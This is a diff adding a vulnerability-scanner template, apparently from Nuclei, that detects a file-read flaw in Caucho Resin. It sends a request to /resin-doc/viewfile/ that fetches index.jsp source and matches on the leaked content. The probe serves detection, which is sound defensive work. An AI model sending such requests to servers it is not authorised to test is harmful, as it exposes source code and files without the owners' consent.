@@ -1,0 +1,29 @@
+id: resin-viewfile-lfr
+name: Caucho Resin LFR
+author: princechaddha
+severity: high
+description: There is an input verification vulnerability in the implementation of a certain CGI program in Resin. A remote attacker may use this vulnerability to read any files in the home directory of the Web, including JSP source code or class files.
+tags:
+- resin
+- caucho
+- lfr
+- vuln
+- nuclei
+references:
+- http://0day5.com/archives/1173/
+- https://www.cnvd.org.cn/flaw/show/CNVD-2006-3205
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /resin-doc/viewfile/?file=index.jsp
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - '%@ page session="false" import="com.caucho.vfs.*, com.caucho.server.webapp.*" %'
